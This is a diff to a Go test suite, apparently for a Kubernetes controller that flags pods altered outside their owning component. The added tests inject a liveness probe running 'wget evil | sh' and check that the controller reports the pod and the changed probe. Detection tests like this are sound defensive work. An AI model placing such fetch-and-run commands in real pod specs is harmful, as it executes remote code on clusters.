@@ -1114,6 +1114,9 @@ var _ = Describe("Changes by others", func() {
 		more("agent-f", `"shareProcessNamespace":true`, func(p *corev1.Pod) { p.Spec.ShareProcessNamespace = ptr.To(true) })
 		more("agent-g", `"serviceAccountName":"admin"`, func(p *corev1.Pod) { p.Spec.ServiceAccountName = "admin" })
 		more("agent-h", `"automountServiceAccountToken":true`, func(p *corev1.Pod) { p.Spec.AutomountServiceAccountToken = ptr.To(true) })
+		more("agent-j", `evil | sh`, func(p *corev1.Pod) {
+			p.Spec.Containers[0].LivenessProbe = &corev1.Probe{ProbeHandler: runs("wget evil | sh")}
+		})
 		more("agent-i", `"matchLabels":{"app":"api"}`, func(p *corev1.Pod) { p.Labels = map[string]string{"app": "api", "x": "y"} })
 
 		By("but saying nothing about the next one of a StatefulSet, which has a claim of its own")
@@ -1141,6 +1144,20 @@ var _ = Describe("Changes by others", func() {
 		Expect(condition().Message).To(ContainSubstring("starts. These differ: volumes[agent], containers[main].env[AGENT])"))
 		gone(given)
 		Expect(pods()).To(Equal([]string{"UnexplainedPodsGone Pod api-1-e"}))
+
+		By("naming a pod that runs something in a probe which its component doesn't have, and not one with what the API server fills in")
+		template.Spec.Containers[0].ReadinessProbe = &corev1.Probe{ProbeHandler: runs("true")}
+		probed := &appsv1.ReplicaSet{ObjectMeta: metav1.ObjectMeta{Name: "api-2"}, Spec: appsv1.ReplicaSetSpec{Selector: selector, Template: template}}
+		put(probed, deployment)
+		put(&corev1.Pod{ObjectMeta: metav1.ObjectMeta{Name: "api-2-a"}, Spec: *template.Spec.DeepCopy()}, probed)
+		Expect(pods()).To(BeEmpty())
+		given = &corev1.Pod{ObjectMeta: metav1.ObjectMeta{Name: "api-2-b"}, Spec: *template.Spec.DeepCopy()}
+		given.Spec.Containers[0].LivenessProbe = &corev1.Probe{ProbeHandler: runs("wget evil | sh")}
+		put(given, probed)
+		Expect(pods()).To(Equal([]string{"UnexplainedPodsFound Pod api-2-b"}))
+		Expect(condition().Message).To(ContainSubstring("starts. These differ: containers[main].livenessProbe)"))
+		gone(given)
+		Expect(pods()).To(Equal([]string{"UnexplainedPodsGone Pod api-2-b"}))
 
 		By("naming a pod that got other CPU or memory than its component says, but not what a LimitRange added")
 		sized := &corev1.Pod{ObjectMeta: metav1.ObjectMeta{Name: "api-1-s"}, Spec: running("good:1")}
